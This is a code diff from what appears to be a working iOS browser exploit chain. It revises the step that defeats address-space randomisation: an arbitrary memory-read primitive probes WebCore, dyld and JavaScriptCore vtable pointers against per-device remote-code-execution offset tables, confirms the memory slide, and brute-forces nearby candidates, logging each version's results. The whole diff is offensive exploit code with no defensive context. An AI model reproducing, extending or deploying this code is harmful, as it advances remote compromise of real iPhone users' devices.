@@ -9372,28 +9372,43 @@ function _scanTable(t, want) {
   }
   return false;
 }
-function _probeSlide(s, o) {
-  if ((s & 0xfffn) !== 0n) return false;
-  const t = _tableOf(_ctxOf(o) + s);
-  if (t === null) return false;
-  return _scanTable(t, _vtOf(o).noPAC() + s);
-}
-function _det(s, o) {
-  const ctx = _ctxOf(o) + s;
-  let out = 'ctx=0x' + ctx.toString(16);
-  let raw = null; try { raw = read64(ctx); } catch (e) { return out + ' read=ERR'; }
-  const p = _bare(raw);
-  out += ' raw=0x' + p.toString(16);
-  const t = _tableOf(ctx);
-  if (t === null) { out += ' tab=no ts=' + _r32(p - 4n) + ' kc=' + _r32(p - 12n); }
-  else {
-    out += ' tab=yes ts=' + t.ts + ' kc=' + t.kc;
-    for (let i = 0; i < 3; i++) { let q = null; try { q = read64(t.p + BigInt(i) * 8n); } catch (e) {} out += ' q' + i + '=0x' + (q === null ? 'x' : _bare(q).toString(16)); }
-  }
-  out += ' want=0x' + (_vtOf(o) + s).toString(16);
-  return out;
-}
-          let _namedCand = null;
+const _vt2Of = (o) => o.WebCore__HTMLDocument_vtable;
+const _vt3Of = (o) => o.dyld__RuntimeState_vtable;
+const _snap = (v) => v - (((v % 0x1000n) + 0x1000n) % 0x1000n);
+const _CACHE_LO = 0x180000000n, _CACHE_HI = 0x280000000n;
+function _codeAt(v) {
+  if (v === undefined || v === null) return null;
+  let q = null; try { q = _bare(read64(v)); } catch (e) { return null; }
+  if (q < _CACHE_LO || q >= _CACHE_HI || (q & 3n) !== 0n) return null;
+  return q;
+}
+function _g1(s, o, f) {
+  const sym = f(o);
+  if (sym === undefined) return null;
+  return _codeAt(sym + s);
+}
+function _gateAt(s, o) {
+  if ((s & 0xfffn) !== 0n) return 0;
+  let n = 0;
+  if (_g1(s, o, _vtOf) !== null) n++;
+  if (_g1(s, o, _vt2Of) !== null) n++;
+  if (_g1(s, o, _vt3Of) !== null) n++;
+  return n;
+}
+function _probeSlide(s, o) { return _gateAt(s, o) >= 2; }
+function _det(s, o) {
+  const ctx = _ctxOf(o) + s;
+  let out = 'g=' + _gateAt(s, o) + ' ctx=0x' + ctx.toString(16);
+  const w = (f) => { const q = _g1(s, o, f); return q === null ? 'x' : '0x' + q.toString(16); };
+  out += ' dw=' + w(_vtOf) + ' hd=' + w(_vt2Of) + ' rt=' + w(_vt3Of);
+  let raw = null; try { raw = read64(ctx); } catch (e) { return out + ' read=ERR'; }
+  const p = _bare(raw);
+  out += ' raw=0x' + p.toString(16);
+  const t = _tableOf(ctx);
+  if (t === null) out += ' tab=no ts=' + _r32(p - 4n) + ' kc=' + _r32(p - 12n);
+  else out += ' tab=yes ts=' + t.ts + ' kc=' + t.kc;
+  return out;
+}          let _namedCand = null;
           let _brute_slide = null;
           let _hit = 'none';
           let _best = null;
@@ -9457,40 +9472,49 @@ function _det(s, o) {
           if (!_candRows.length && rce_offsets['iPhone16,2_22G86']) _candRows = ['iPhone16,2_22G86'];
           if (!_candRows.length) _candRows = _rows.slice(0, 1);
 
-          let _proven = null;
-let _gateSeen = false;
-outer5: for (const _k of _candRows) {
-  const _o = rce_offsets[_k];
-  if (!_o || !_o.jsc_base) continue;
-  const _sA2 = jsc_base - _o.jsc_base;
-  const _dA = _det(_sA2, _o);
-  print('v74: ' + _k + ' detA ' + _dA);
-  if (_dA.indexOf(' tab=yes') >= 0) _gateSeen = true;
-  if (_probeSlide(_sA2, _o)) { _proven = { k: _k, s: _sA2 }; print('v74: PROVEN A ' + _k); break outer5; }
-  if ((_sA2 & 0xfffn) === 0n && _sA2 !== 0n) {
-    const _d0 = _det(0n, _o);
-    print('v74: ' + _k + ' det0 ' + _d0);
-    if (_d0.indexOf(' tab=yes') >= 0) _gateSeen = true;
-    if (_probeSlide(0n, _o)) { _proven = { k: _k, s: 0n }; print('v74: PROVEN 0 ' + _k); break outer5; }
-  }
-}
-
-device_model = _proven ? _proven.k : _candRows[0];
-offsets = rce_offsets[device_model];
-if (!offsets) { print('RESOLVE FAIL no offsets'); throw new Error('device unresolved'); }
-slide = _proven ? _proven.s : (jsc_base - offsets.jsc_base);
-print('v74: dev=' + device_model + ' slide=' + slide.hex() + ' proven=' + (_proven ? 'yes' : 'no') + ' gate=' + (_gateSeen ? 'yes' : 'no'));
-if (!_proven) {
-  let _f = null;
-  for (let k = 1n; k <= 0x80n && !_f; k++) {
-    for (const c of [slide + k * 0x1000n, slide - k * 0x1000n]) {
-      if (_probeSlide(c, offsets)) { _f = c; break; }
-    }
-  }
-  if (_f) { slide = _f; print('v74: probe shifted ' + _f.hex()); }
-  else print('v74: probe near-cold');
-}
-          _brute_slide = slide;
+          let _proven = null;
+          let _gateSeen = false;
+          const _o0 = rce_offsets[_candRows[0]];
+          let _slideA = jsc_base - _o0.jsc_base;
+          device_model = _candRows[0];
+          offsets = rce_offsets[device_model];
+          if (!offsets) { print('v75: RESOLVE FAIL no offsets'); throw new Error('device unresolved'); }
+          print('v75: dev=' + device_model + ' slideA=' + _slideA.hex() + ' gA=' + _gateAt(_slideA, offsets) + ' g0=' + _gateAt(0n, offsets) + ' magic=0x' + _r32(jsc_base).toString(16) + ' rows=' + _candRows.length + ' probe-start');
+          try {
+            outer5: for (const _k of _candRows) {
+              const _o = rce_offsets[_k];
+              if (!_o || !_o.jsc_base) continue;
+              const _sA2 = jsc_base - _o.jsc_base;
+              const _gA2 = _gateAt(_sA2, _o);
+              print('v75: ' + _k + ' detA ' + _det(_sA2, _o));
+              if (_gA2 >= 2) { _gateSeen = true; _proven = { k: _k, s: _sA2 }; print('v75: PROVEN A ' + _k); break outer5; }
+              if ((_sA2 & 0xfffn) === 0n && _sA2 !== 0n) {
+                const _g0 = _gateAt(0n, _o);
+                print('v75: ' + _k + ' det0 ' + _det(0n, _o));
+                if (_g0 >= 2) {
+                  _gateSeen = true;
+                  if (_g0 >= 3 && _gA2 === 0) { _proven = { k: _k, s: 0n }; print('v75: PROVEN 0 ' + _k); break outer5; }
+                }
+              }
+            }
+          } catch (e) { print('v75: probe THREW ' + (e && e.message)); }
+          device_model = _proven ? _proven.k : _candRows[0];
+          offsets = rce_offsets[device_model];
+          if (!offsets) { print('v75: RESOLVE FAIL no offsets'); throw new Error('device unresolved'); }
+          slide = _proven ? _proven.s : _slideA;
+          print('v75: VERDICT dev=' + device_model + ' slide=' + slide.hex() + ' proven=' + (_proven ? 'yes' : 'no') + ' gate=' + (_gateSeen ? 'yes' : 'no') + ' magic=0x' + _r32(jsc_base).toString(16));
+          if (!_proven) {
+            let _f = null;
+            try {
+              for (let k = 1n; k <= 0x20n && !_f; k++) {
+                for (const c of [slide + k * 0x1000n, slide - k * 0x1000n]) {
+                  if (_probeSlide(c, offsets)) { _f = c; break; }
+                }
+              }
+            } catch (e) { print('v75: brute THREW ' + (e && e.message)); }
+            if (_f) { slide = _f; print('v75: probe shifted ' + _f.hex()); }
+            else print('v75: probe near-cold keep ' + slide.hex());
+          }          _brute_slide = slide;
           _hit = device_model + '@' + slide.hex();
           chipset = device_chipset[device_model];
           p_deviceModel = device_model;
@@ -9512,7 +9536,7 @@ if (!_proven) {
             if (_brute_slide !== null) _seeds.push(_brute_slide);
             outer2: for (const _sd of _seeds) {
               const _s0 = _snap(_sd);
-              for (let k = 0n; k <= 0x80n; k++) {
+              for (let k = 0n; k <= 0x20n; k++) {
                 for (const s of [_s0 + k * 0x1000n, _s0 - k * 0x1000n]) {
                   if (_probeSlide(s, offsets)) { slide = s; print('slide_seed_hit ' + s.hex()); break outer2; }
                 }
